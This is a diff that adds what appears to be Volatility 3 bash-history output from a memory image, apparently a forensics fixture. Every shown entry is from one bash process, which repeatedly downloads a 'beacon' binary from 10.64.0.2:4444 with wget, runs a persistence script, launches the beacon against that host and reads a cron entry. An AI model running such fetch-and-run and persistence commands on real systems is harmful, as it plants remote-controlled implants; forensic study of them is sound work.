@@ -1,0 +1,12 @@
+Volatility 3 Framework 2.28.2
+
+PID	Process	CommandTime	Command
+
+13398	bash	2026-12-30 16:05:04.000000 UTC	wget -qO /tmp/beacon http://10.64.0.2:4444/beacon
+13398	bash	2026-12-30 16:05:04.000000 UTC	bash /tmp/persistence.sh
+13398	bash	2026-12-30 16:05:04.000000 UTC	/opt/beacon/beacon --host 10.64.0.2 --port 4444 --attempts 3 --log /var/log/twin-beacon.log
+13398	bash	2026-12-30 16:05:04.000000 UTC	cat /etc/cron.d/twin-beacon
+13398	bash	2026-12-30 16:05:05.000000 UTC	wget -qO /tmp/beacon http://10.64.0.2:4444/beacon
+13398	bash	2026-12-30 16:05:06.000000 UTC	bash /tmp/persistence.sh
+13398	bash	2026-12-30 16:05:08.000000 UTC	/opt/beacon/beacon --host 10.64.0.2 --port 4444 --attempts 3 --log /var/log/twin-beacon.log
+13398	bash	2026-12-30 16:05:18.000000 UTC	cat /etc/cron.d/twin-beacon
